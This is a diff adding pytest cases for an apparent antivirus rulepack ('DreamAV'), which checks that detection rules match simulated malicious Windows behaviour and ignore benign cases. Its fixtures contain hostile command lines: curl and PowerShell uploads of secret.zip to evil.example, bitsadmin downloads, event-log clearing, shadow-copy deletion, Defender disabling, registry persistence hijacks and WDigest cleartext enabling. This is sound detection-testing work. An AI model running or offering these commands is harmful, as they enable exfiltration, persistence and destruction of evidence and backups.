@@ -1060,7 +1060,7 @@ def test_rulepack_third_wave_false_positive_guards(api: str, kwargs: dict[str, A
 
 
 def test_rulepack_fourth_wave_metadata():
-    assert rp.API_RULEPACK_VERSION == "1.3.0"
+    assert rp.API_RULEPACK_VERSION >= "1.3.0"
     assert len(rp.BUILTIN_API_RULES) >= 677
 
 
@@ -1479,3 +1479,416 @@ def test_rulepack_fourth_wave_normal_system_calls_stay_clean():
                          file_path=r"C:\Users\Alice\Downloads\a.lnk",
                          file_target=r"C:\Users\Alice\AppData\Roaming\Microsoft\Windows"
                                      r"\Start Menu\Programs\Startup\a.lnk")) == set()
+
+
+# ---------------------------------------------------------------------------
+# Fifth-wave rule coverage (rulepack 1.4.0)
+
+DREAMAV = r"C:\Program Files\DreamAV\dreamav.exe"
+CHROME_PROC = r"C:\Program Files\Google\Chrome\Application\chrome.exe"
+
+
+def test_rulepack_fifth_wave_metadata():
+    assert rp.API_RULEPACK_VERSION == "1.4.0"
+    assert len(rp.BUILTIN_API_RULES) >= 761
+    summary = rp.rulepack_summary()
+    assert summary["enforcements"]["block"] >= 520
+    assert summary["enforcements"]["alert"] >= 241
+    assert summary["severities"]["critical"] >= 288
+    # 内置规则 ID 唯一，且第五轮新增规则均以 dreamav.api 命名空间注册。
+    ids = {rule["id"] for rule in rp.BUILTIN_API_RULES}
+    assert len(ids) == len(rp.BUILTIN_API_RULES)
+    assert all(rule_id.startswith("dreamav.api.") for rule_id in ids)
+
+
+@pytest.mark.parametrize(
+    ("api", "kwargs", "expected"),
+    [
+        # 13.1 内存/线程/令牌/句柄
+        ("ReadProcessMemory", {"target_image": DREAMAV},
+         "dreamav.api.defense_tamper.read_dreamav_memory_sensitive"),
+        ("ReadProcessMemory", {"target_image": r"C:\Windows\System32\winlogon.exe"},
+         "dreamav.api.credential_access.read_security_core_high_risk_block"),
+        ("ReadProcessMemory", {"target_image": CHROME_PROC},
+         "dreamav.api.credential_access.read_browser_memory_high_risk"),
+        ("WriteProcessMemory", {"target_image": CHROME_PROC},
+         "dreamav.api.memory_injection.write_browser_memory_high_risk"),
+        ("VirtualAllocEx", {"target_image": DREAMAV, "protection": 0x40},
+         "dreamav.api.defense_tamper.alloc_dreamav_exec_sensitive"),
+        ("VirtualAllocEx", {"target_image": CHROME_PROC, "protection": 0x40},
+         "dreamav.api.memory_injection.alloc_exec_browser_high_risk"),
+        ("VirtualProtectEx", {"target_image": DREAMAV, "protection": 0x40},
+         "dreamav.api.defense_tamper.protect_dreamav_exec_sensitive"),
+        ("VirtualProtectEx", {"target_image": CHROME_PROC, "protection": 0x40},
+         "dreamav.api.memory_injection.protect_exec_browser_high_risk"),
+        ("MapViewOfFile", {"target_image": DREAMAV, "protection": 0x40},
+         "dreamav.api.defense_tamper.mapview_dreamav_exec_sensitive"),
+        ("MapViewOfFile", {"target_image": CHROME_PROC, "protection": 0x40},
+         "dreamav.api.memory_injection.mapview_browser_exec_high_risk"),
+        ("QueueUserAPC", {"target_image": DREAMAV},
+         "dreamav.api.defense_tamper.apc_dreamav_sensitive"),
+        ("SetThreadContext", {"target_image": DREAMAV},
+         "dreamav.api.defense_tamper.set_context_dreamav_sensitive"),
+        ("CreateRemoteThread", {"target_image": CHROME_PROC},
+         "dreamav.api.memory_injection.thread_create_browser_high_risk"),
+        ("QueueUserAPC", {"target_image": CHROME_PROC},
+         "dreamav.api.memory_injection.apc_browser_high_risk"),
+        ("SetThreadContext", {"target_image": CHROME_PROC},
+         "dreamav.api.memory_injection.set_context_browser_high_risk"),
+        ("OpenProcess", {"target_image": CHROME_PROC, "desired_access": 0x0008},
+         "dreamav.api.memory_injection.open_browser_write_access_high_risk"),
+        ("OpenProcessToken", {"target_image": CHROME_PROC},
+         "dreamav.api.credential_access.open_browser_token_high_risk"),
+        ("DuplicateTokenEx", {},
+         "dreamav.api.credential_access.duplicate_token_ex_high_risk"),
+        # 13.2 命令行 / LOLBin
+        ("CreateProcessW", {"command_line": "fltmc.exe unload EvilFilter"},
+         "dreamav.api.defense_tamper.cmd_fltmc_unload_filter"),
+        ("CreateProcessW", {"command_line": "fsutil.exe usn deletejournal /d C:"},
+         "dreamav.api.defense_evasion.cmd_fsutil_usn_deletejournal"),
+        ("CreateProcessW",
+         {"command_line": "auditpol.exe /set /category:* /success:disable /failure:disable"},
+         "dreamav.api.defense_evasion.cmd_auditpol_disable_all"),
+        ("CreateProcessW",
+         {"command_line": "bcdedit.exe /set {current} hypervisorlaunchtype off"},
+         "dreamav.api.defense_evasion.cmd_bcdedit_hypervisorlaunchtype_off"),
+        ("CreateProcessW", {"command_line": "bcdedit.exe /set {current} safeboot minimal"},
+         "dreamav.api.defense_evasion.cmd_bcdedit_safeboot"),
+        ("CreateProcessW", {"command_line": r"diskshadow.exe /s C:\Users\Public\shadow.txt"},
+         "dreamav.api.impact.cmd_diskshadow_script_suspicious"),
+        ("CreateProcessW",
+         {"command_line": r'powershell.exe -c "Get-CimInstance Win32_ShadowCopy | Remove-CimInstance"'},
+         "dreamav.api.impact.cmd_shadowcopy_remove_powershell"),
+        ("CreateProcessW",
+         {"command_line": r'powershell.exe -c "Disable-BitLocker -MountPoint C:"'},
+         "dreamav.api.impact.cmd_disable_bitlocker_cmdlet"),
+        ("CreateProcessW", {"command_line": "wevtutil.exe clear-log Security"},
+         "dreamav.api.defense_evasion.cmd_wevtutil_clear_core_channel"),
+        ("CreateProcessW", {"command_line": "powershell.exe Clear-EventLog -LogName Security"},
+         "dreamav.api.defense_evasion.cmd_powershell_clear_core_eventlog"),
+        ("CreateProcessW",
+         {"command_line": r'sc.exe create EvilSvc binPath= "C:\Users\Public\evil.exe" start= auto'},
+         "dreamav.api.service.cmd_sc_create_service_suspicious_binary"),
+        ("CreateProcessW", {"command_line": "sc.exe config windefend start= disabled"},
+         "dreamav.api.defense_tamper.cmd_sc_config_security_disabled"),
+        ("CreateProcessW",
+         {"command_line": r'schtasks.exe /create /tn Updater /tr "powershell.exe -enc AAA" '
+                          r"/sc daily /ru SYSTEM /rl HIGHEST"},
+         "dreamav.api.persistence.cmd_schtasks_create_system_suspicious"),
+        ("CreateProcessW",
+         {"command_line": r'reg.exe add "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion'
+                          r'\Image File Execution Options\sethc.exe" /v Debugger /t REG_SZ '
+                          r'/d "C:\Users\Public\evil.exe" /f'},
+         "dreamav.api.persistence.cmd_reg_add_ifeo_debugger"),
+        ("CreateProcessW",
+         {"command_line": r'reg.exe add "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion'
+                          r'\SilentProcessExit\notepad.exe" /v MonitorProcess /d '
+                          r'"C:\Users\Public\evil.exe" /f'},
+         "dreamav.api.persistence.cmd_reg_add_ifeo_silentprocessexit"),
+        ("CreateProcessW",
+         {"command_line": r'reg.exe add "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion'
+                          r'\Windows" /v AppInit_DLLs /t REG_SZ /d "C:\Users\Public\evil.dll" /f'},
+         "dreamav.api.persistence.cmd_reg_add_appinit_dlls"),
+        ("CreateProcessW",
+         {"command_line": r'reg.exe add "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion'
+                          r'\Winlogon" /v Userinit /t REG_SZ /d '
+                          r'"C:\Windows\system32\userinit.exe,C:\Users\Public\evil.exe" /f'},
+         "dreamav.api.persistence.cmd_reg_add_winlogon_suspicious"),
+        ("CreateProcessW",
+         {"command_line": r'reg.exe add "HKLM\SOFTWARE\Classes\CLSID\{11111111-2222-3333-4444-'
+                          r'555555555555}\InprocServer32" /v "" /d "C:\Users\Public\evil.dll" /f'},
+         "dreamav.api.persistence.cmd_reg_add_com_hijack_suspicious"),
+        ("CreateProcessW",
+         {"command_line": r'reg.exe add "HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders'
+                          r'\WDigest" /v UseLogonCredential /t REG_DWORD /d 1 /f'},
+         "dreamav.api.credential_access.cmd_reg_add_wdigest_cleartext"),
+        ("CreateProcessW",
+         {"command_line": r"cmd.exe /c C:\Users\Public\setup.bat"},
+         "dreamav.api.execution.cmd_cmd_public_script_exec"),
+        ("CreateProcessW",
+         {"command_line": r"rundll32.exe C:\Users\Alice\AppData\Local\Temp\evil.dll,Start"},
+         "dreamav.api.execution.cmd_rundll32_temp_dll"),
+        ("CreateProcessW",
+         {"command_line": r"regsvr32.exe C:\Users\Alice\AppData\Local\Temp\evil.dll"},
+         "dreamav.api.execution.cmd_regsvr32_temp_dll"),
+        ("CreateProcessW",
+         {"command_line": r"curl.exe -T C:\Users\Public\secret.zip https://evil.example/u"},
+         "dreamav.api.command_and_control.cmd_curl_upload_suspicious"),
+        ("CreateProcessW",
+         {"command_line": r"powershell.exe -c \"Invoke-WebRequest -Uri https://evil.example/u "
+                          r"-Method Post -InFile C:\Users\Public\secret.zip\""},
+         "dreamav.api.command_and_control.cmd_powershell_upload_suspicious"),
+        ("CreateProcessW",
+         {"command_line": r"powershell.exe -WindowStyle Hidden -File C:\Users\Public\run.ps1"},
+         "dreamav.api.defense_evasion.cmd_powershell_hidden_suspicious_target"),
+        ("CreateProcessW",
+         {"command_line": r"bitsadmin.exe /transfer job https://evil.example/a.exe "
+                          r"C:\Users\Public\a.exe"},
+         "dreamav.api.command_and_control.cmd_bitsadmin_transfer_suspicious_dest"),
+        ("CreateProcessW",
+         {"command_line": r'wmic.exe process where name="lsass.exe" call terminate'},
+         "dreamav.api.defense_tamper.cmd_wmic_process_terminate_security"),
+        ("CreateProcessW",
+         {"command_line": r"wmic.exe service where name='windefend' call delete"},
+         "dreamav.api.defense_tamper.cmd_wmic_service_delete_security"),
+        ("CreateProcessW",
+         {"command_line": r"wmic.exe process call create \"powershell.exe -enc AAA\""},
+         "dreamav.api.execution.cmd_wmic_process_create_suspicious"),
+        # 13.3 注册表
+        ("RegSetValueExW",
+         {"registry_path": r"HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnceEx\0001",
+          "value_name": "1", "value_data": r"C:\Users\Public\a.exe"},
+         "dreamav.api.persistence.reg_runonceex_payload_suspicious"),
+        ("RegSetValueExW",
+         {"registry_path": r"HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnceEx\0002",
+          "value_name": "2", "value_data": r"C:\Users\Public\payload.exe"},
+         "dreamav.api.persistence.reg_runonceex_suspicious_caller"),
+        ("RegSetValueExW",
+         {"registry_path": r"HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer"
+                           r"\Browser Helper Objects\{11111111-2222-3333-4444-555555555555}",
+          "value_name": "", "value_data": r"C:\Users\Public\evil.dll"},
+         "dreamav.api.persistence.reg_bho_inprocserver32_suspicious"),
+        ("RegSetValueExW",
+         {"registry_path": r"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\AeDebug",
+          "value_name": "Debugger", "value_data": r"C:\Users\Public\sethc.exe"},
+         "dreamav.api.persistence.reg_aedebug_debugger_suspicious"),
+        ("RegSetValueExW",
+         {"registry_path": r"HKCU\Control Panel\Desktop", "value_name": "SCRNSAVE.EXE",
+          "value_data": r"C:\Users\Public\a.scr", "image": TOOLS_APP},
+         "dreamav.api.persistence.reg_screensaver_executable_suspicious"),
+        ("RegSetValueExW",
+         {"registry_path": r"HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer"
+                           r"\User Shell Folders",
+          "value_name": "Startup", "value_data": r"C:\Users\Public\startup", "image": TOOLS_APP},
+         "dreamav.api.persistence.reg_user_shell_folders_startup_suspicious"),
+        ("RegSetValueExW",
+         {"registry_path": r"HKLM\SYSTEM\CurrentControlSet\Control\NetworkProvider\Order",
+          "value_name": "ProviderOrder", "value_data": "EvilNP"},
+         "dreamav.api.persistence.reg_network_provider_order_high_risk"),
+        ("RegSetValueExW",
+         {"registry_path": r"HKLM\SOFTWARE\Microsoft\PowerShell\1\ShellIds\Microsoft.PowerShell",
+          "value_name": "ExecutionPolicy", "value_data": "Bypass", "image": TOOLS_APP},
+         "dreamav.api.defense_evasion.reg_powershell_executionpolicy_bypass"),
+        ("RegSetValueExW",
+         {"registry_path": r"HKLM\SOFTWARE\Microsoft\Windows Defender\Features",
+          "value_name": "TamperProtection", "value_data": "0", "image": TOOLS_APP},
+         "dreamav.api.defense_evasion.reg_defender_tamper_protection_disable"),
+        ("RegSetValueExW",
+         {"registry_path": r"HKCU\Software\Microsoft\Office\16.0\Excel\Security",
+          "value_name": "VBAWarnings", "value_data": "1", "image": TOOLS_APP},
+         "dreamav.api.defense_evasion.reg_office_vbawarnings_enable_all"),
+        ("RegSetValueExW",
+         {"registry_path": r"HKCU\Software\Microsoft\Office\16.0\Excel\Security",
+          "value_name": "AccessVBOM", "value_data": "1", "image": TOOLS_APP},
+         "dreamav.api.defense_evasion.reg_office_accessvbom_enable"),
+        ("RegSetValueExW",
+         {"registry_path": r"HKLM\SYSTEM\CurrentControlSet\Control\Print\Monitors\EvilMonitor",
+          "value_name": "Driver", "value_data": r"C:\Users\Public\evil.dll"},
+         "dreamav.api.persistence.reg_print_monitor_high_risk_block"),
+        ("RegSetValueExW",
+         {"registry_path": r"HKLM\SYSTEM\CurrentControlSet\Services\WinSock2\Parameters"
+                           r"\Protocol_Catalog9\Catalog_Entries\000000000001",
+          "value_name": "PackedCatalogItem", "value_data": "EvilLSP"},
+         "dreamav.api.persistence.reg_winsock_layered_provider_high_risk"),
+        ("RegSetValueExW",
+         {"registry_path": r"HKLM\SYSTEM\CurrentControlSet\Services\W32Time\TimeProviders"
+                           r"\EvilProvider",
+          "value_name": "DllName", "value_data": r"C:\Users\Public\evil.dll"},
+         "dreamav.api.persistence.reg_timeprovider_dll_high_risk"),
+        # 13.4 文件删除 / 移动
+        ("DeleteFileW", {"file_path": r"C:\Windows\System32\config\RegBack\SOFTWARE"},
+         "dreamav.api.impact.delete_regback_hives_sensitive"),
+        ("MoveFileExW",
+         {"file_path": r"C:\Windows\System32\config\RegBack\SOFTWARE",
+          "file_target": r"C:\Users\Public\SOFTWARE"},
+         "dreamav.api.impact.move_regback_hives_sensitive"),
+        ("DeleteFileW", {"file_path": r"C:\Windows\System32\GroupPolicy\Machine\Registry.pol"},
+         "dreamav.api.defense_evasion.delete_group_policy_disk_high_risk"),
+        ("MoveFileExW",
+         {"file_path": r"C:\Windows\System32\GroupPolicy\Machine\Registry.pol",
+          "file_target": r"C:\Users\Public\Registry.pol"},
+         "dreamav.api.defense_evasion.move_group_policy_disk_high_risk"),
+        ("DeleteFileW", {"file_path": r"C:\Windows\System32\Tasks\EvilTask"},
+         "dreamav.api.defense_evasion.delete_scheduled_task_file_high_risk"),
+        ("MoveFileExW",
+         {"file_path": r"C:\Windows\System32\Tasks\EvilTask",
+          "file_target": r"C:\Users\Public\EvilTask"},
+         "dreamav.api.defense_evasion.move_scheduled_task_file_high_risk"),
+        ("DeleteFileW",
+         {"file_path": r"C:\Windows\System32\CatRoot2\{F750E6C3-38EE-11D1-85E5-00C04FC295EE}\catdb"},
+         "dreamav.api.defense_tamper.delete_catroot2_high_risk"),
+        ("DeleteFileW", {"file_path": r"C:\Windows\System32\wbem\Repository\OBJECTS.DATA"},
+         "dreamav.api.defense_tamper.delete_wbem_repository_high_risk"),
+        ("DeleteFileW", {"file_path": r"C:\System Volume Information\eviltmp.dat"},
+         "dreamav.api.impact.delete_system_volume_information_high_risk"),
+        ("DeleteFileW", {"file_path": r"D:\WindowsImageBackup\PC\Backup.vhdx"},
+         "dreamav.api.impact.delete_windows_image_backup_high_risk"),
+        ("MoveFileExW",
+         {"file_path": r"D:\WindowsImageBackup\PC\Backup.vhdx",
+          "file_target": r"C:\Users\Public\Backup.vhdx"},
+         "dreamav.api.impact.move_windows_image_backup_high_risk"),
+        ("DeleteFileW", {"file_path": r"C:\Windows\NTDS\ntds.dit"},
+         "dreamav.api.impact.delete_ntds_database_sensitive"),
+        ("MoveFileExW",
+         {"file_path": r"C:\Windows\NTDS\ntds.dit",
+          "file_target": r"C:\Users\Public\ntds.dit"},
+         "dreamav.api.credential_access.move_ntds_database_sensitive"),
+        # 13.5 管道 / 模块 / 云元数据
+        ("CreateFileW", {"pipe_name": r"\\.\pipe\protected_storage"},
+         "dreamav.api.lateral_movement.pipe_open_protected_storage_high_risk"),
+        ("CreateNamedPipeW", {"image": TOOLS_APP, "pipe_name": r"\\.\pipe\protected_storage"},
+         "dreamav.api.lateral_movement.pipe_create_protected_storage_untrusted"),
+        ("CreateFileW", {"pipe_name": r"\\.\pipe\cryptsvc"},
+         "dreamav.api.lateral_movement.pipe_open_cryptsvc_high_risk"),
+        ("CreateNamedPipeW", {"image": TOOLS_APP, "pipe_name": r"\\.\pipe\cryptsvc"},
+         "dreamav.api.lateral_movement.pipe_create_cryptsvc_untrusted"),
+        ("CreateFileW", {"pipe_name": r"\\.\pipe\docker_engine"},
+         "dreamav.api.lateral_movement.pipe_open_docker_engine_high_risk"),
+        ("CreateNamedPipeW", {"image": TOOLS_APP, "pipe_name": r"\\.\pipe\docker_engine"},
+         "dreamav.api.lateral_movement.pipe_create_docker_engine_untrusted"),
+        ("LdrLoadDll", {"image": TOOLS_APP, "module": r"C:\Windows\Temp\evil.dll"},
+         "dreamav.api.persistence.module_load_windows_temp_block"),
+        ("LdrLoadDll", {"module": r"C:\Users\Public\DreamAV\evil.dll"},
+         "dreamav.api.defense_tamper.module_load_dreamav_impersonation_suspicious"),
+        ("WinHttpConnect", {"network_host": "169.254.169.254", "network_port": 80},
+         "dreamav.api.credential_access.connect_cloud_metadata_high_risk"),
+        ("WinHttpConnect",
+         {"image": TOOLS_APP, "network_host": "169.254.170.2", "network_port": 80},
+         "dreamav.api.credential_access.connect_cloud_metadata_non_appdata"),
+    ],
+)
+def test_rulepack_matches_fifth_wave_behaviors(api: str, kwargs: dict[str, Any],
+                                               expected: str):
+    matched = _matched(_ctx(api, **kwargs))
+    assert expected in matched, sorted(matched)
+
+
+@pytest.mark.parametrize(
+    ("api", "kwargs", "unexpected"),
+    [
+        # 受信 Program Files 进程读取浏览器/安全进程属于正常安全软件行为。
+        ("ReadProcessMemory", {"image": PROGRAM_FILES_APP, "target_image": CHROME_PROC},
+         "dreamav.api.credential_access.read_browser_memory_high_risk"),
+        ("ReadProcessMemory", {"image": PROGRAM_FILES_APP, "target_image": DREAMAV},
+         "dreamav.api.defense_tamper.read_dreamav_memory_sensitive"),
+        ("VirtualAllocEx",
+         {"image": PROGRAM_FILES_APP, "target_image": DREAMAV, "protection": 0x40},
+         "dreamav.api.defense_tamper.alloc_dreamav_exec_sensitive"),
+        ("VirtualAllocEx",
+         {"image": PROGRAM_FILES_APP, "target_image": CHROME_PROC, "protection": 0x40},
+         "dreamav.api.memory_injection.alloc_exec_browser_high_risk"),
+        ("OpenProcessToken", {"image": PROGRAM_FILES_APP, "target_image": CHROME_PROC},
+         "dreamav.api.credential_access.open_browser_token_high_risk"),
+        # 正常管理命令/查询不应命中高置信度命令行规则。
+        ("CreateProcessW", {"image": PROGRAM_FILES_APP,
+                            "command_line": "auditpol.exe /get /category:*"},
+         "dreamav.api.defense_evasion.cmd_auditpol_disable_all"),
+        ("CreateProcessW", {"image": PROGRAM_FILES_APP, "command_line": "bcdedit.exe /enum"},
+         "dreamav.api.defense_evasion.cmd_bcdedit_hypervisorlaunchtype_off"),
+        ("CreateProcessW",
+         {"image": PROGRAM_FILES_APP,
+          "command_line": r"diskshadow.exe /s C:\Program Files\Vendor\script.txt"},
+         "dreamav.api.impact.cmd_diskshadow_script_suspicious"),
+        ("CreateProcessW",
+         {"image": PROGRAM_FILES_APP,
+          "command_line": r"powershell.exe -WindowStyle Hidden -File C:\Program Files\Vendor\update.ps1"},
+         "dreamav.api.defense_evasion.cmd_powershell_hidden_suspicious_target"),
+        ("CreateProcessW",
+         {"image": PROGRAM_FILES_APP,
+          "command_line": r"schtasks.exe /create /tn Backup /tr 'C:\Program Files\Vendor\backup.exe' /sc daily"},
+         "dreamav.api.persistence.cmd_schtasks_create_system_suspicious"),
+        ("CreateProcessW",
+         {"image": PROGRAM_FILES_APP,
+          "command_line": r"curl.exe -o C:\Users\Public\a.exe https://vendor.example/a.exe"},
+         "dreamav.api.command_and_control.cmd_curl_upload_suspicious"),
+        ("CreateProcessW",
+         {"image": PROGRAM_FILES_APP,
+          "command_line": r'reg.exe add "HKCU\Software\Vendor\App" /v Theme /d 0 /f'},
+         "dreamav.api.persistence.cmd_reg_add_ifeo_debugger"),
+        ("CreateProcessW",
+         {"image": PROGRAM_FILES_APP, "command_line": r"regsvr32.exe C:\Program Files\Vendor\a.dll"},
+         "dreamav.api.execution.cmd_regsvr32_temp_dll"),
+        # 正常注册表配置（非恶意值/可信路径写入）不触发第五轮规则。
+        ("RegSetValueExW",
+         {"registry_path": r"HKCU\Software\Microsoft\Office\16.0\Excel\Security",
+          "value_name": "VBAWarnings", "value_data": "2", "image": TOOLS_APP},
+         "dreamav.api.defense_evasion.reg_office_vbawarnings_enable_all"),
+        ("RegSetValueExW",
+         {"registry_path": r"HKLM\SOFTWARE\Microsoft\PowerShell\1\ShellIds\Microsoft.PowerShell",
+          "value_name": "ExecutionPolicy", "value_data": "RemoteSigned", "image": TOOLS_APP},
+         "dreamav.api.defense_evasion.reg_powershell_executionpolicy_bypass"),
+        ("RegSetValueExW",
+         {"registry_path": r"HKLM\SOFTWARE\Microsoft\Windows Defender\Features",
+          "value_name": "TamperProtection", "value_data": "5", "image": TOOLS_APP},
+         "dreamav.api.defense_evasion.reg_defender_tamper_protection_disable"),
+        # 受信 Program Files 进程清理自身策略/计划任务/备份目录不触发高风险目录规则。
+        ("DeleteFileW",
+         {"image": PROGRAM_FILES_APP,
+          "file_path": r"C:\Windows\System32\GroupPolicy\Machine\Registry.pol"},
+         "dreamav.api.defense_evasion.delete_group_policy_disk_high_risk"),
+        ("DeleteFileW",
+         {"image": PROGRAM_FILES_APP, "file_path": r"C:\Windows\System32\Tasks\VendorTask"},
+         "dreamav.api.defense_evasion.delete_scheduled_task_file_high_risk"),
+        ("DeleteFileW",
+         {"image": PROGRAM_FILES_APP, "file_path": r"C:\Windows\System32\config\RegBack\SOFTWARE"},
+         "dreamav.api.impact.delete_regback_hives_sensitive"),
+        ("DeleteFileW",
+         {"image": PROGRAM_FILES_APP, "file_path": r"C:\Windows\NTDS\ntds.dit"},
+         "dreamav.api.impact.delete_ntds_database_sensitive"),
+        # 受信程序连接 Docker/系统命名管道、从 Windows Temp 加载模块属于正常服务行为。
+        ("CreateFileW",
+         {"image": PROGRAM_FILES_APP, "pipe_name": r"\\.\pipe\docker_engine"},
+         "dreamav.api.lateral_movement.pipe_open_docker_engine_high_risk"),
+        ("CreateNamedPipeW",
+         {"image": PROGRAM_FILES_APP, "pipe_name": r"\\.\pipe\protected_storage"},
+         "dreamav.api.lateral_movement.pipe_create_protected_storage_untrusted"),
+        ("LdrLoadDll",
+         {"image": PROGRAM_FILES_APP, "module": r"C:\Windows\Temp\vendor.dll"},
+         "dreamav.api.persistence.module_load_windows_temp_block"),
+        # 受信云管理工具访问实例元数据不触发第五轮外联规则。
+        ("WinHttpConnect",
+         {"image": PROGRAM_FILES_APP, "network_host": "169.254.169.254", "network_port": 80},
+         "dreamav.api.credential_access.connect_cloud_metadata_high_risk"),
+        ("WinHttpConnect",
+         {"image": PROGRAM_FILES_APP, "network_host": "169.254.170.2", "network_port": 80},
+         "dreamav.api.credential_access.connect_cloud_metadata_non_appdata"),
+    ],
+)
+def test_rulepack_fifth_wave_false_positive_guards(api: str, kwargs: dict[str, Any],
+                                                   unexpected: str):
+    assert unexpected not in _matched(_ctx(api, **kwargs))
+
+
+def test_rulepack_fifth_wave_normal_system_calls_stay_clean():
+    assert _matched(_ctx("CreateProcessW",
+                         image=PROGRAM_FILES_APP,
+                         command_line="fltmc.exe filters")) == set()
+    assert _matched(_ctx("CreateProcessW",
+                         image=PROGRAM_FILES_APP,
+                         command_line="wevtutil.exe qe Security /c:1 /rd:true /f:text")) == set()
+    assert _matched(_ctx("CreateProcessW",
+                         image=PROGRAM_FILES_APP,
+                         command_line="sc.exe query windefend")) == set()
+    assert _matched(_ctx("RegSetValueExW",
+                         image=PROGRAM_FILES_APP,
+                         registry_path=r"HKCU\Software\Vendor\App",
+                         value_name="Theme", value_data="dark")) == set()
+    assert _matched(_ctx("DeleteFileW",
+                         image=PROGRAM_FILES_APP,
+                         file_path=r"C:\Users\Alice\AppData\Local\Temp\vendor-setup.tmp")) == set()
+    # 便携浏览器在 Downloads 打开自身令牌（非跨进程）不触发高风险令牌规则。
+    assert "dreamav.api.credential_access.open_browser_token_high_risk" not in _matched(
+        _ctx("OpenProcessToken",
+             image=r"C:\Users\Alice\Downloads\chrome.exe",
+             target_image=CHROME_PROC, pid=1000, target_pid=1000))
+    # 便携 Docker CLI / VPN 安装器从 Downloads 运行不触发管道与 Winsock 阻断。
+    assert "dreamav.api.lateral_movement.pipe_open_docker_engine_high_risk" not in _matched(
+        _ctx("CreateFileW",
+             image=r"C:\Users\Alice\Downloads\docker.exe",
+             pipe_name=r"\\.\pipe\docker_engine"))
+    assert "dreamav.api.persistence.reg_winsock_layered_provider_high_risk" not in _matched(
+        _ctx("RegSetValueExW",
+             image=r"C:\Users\Alice\Downloads\vpn_setup.exe",
+             registry_path=r"HKLM\SYSTEM\CurrentControlSet\Services\WinSock2\Parameters"
+                           r"\Protocol_Catalog9\Catalog_Entries\000000000001",
+             value_name="PackedCatalogItem", value_data="VendorLSP"))
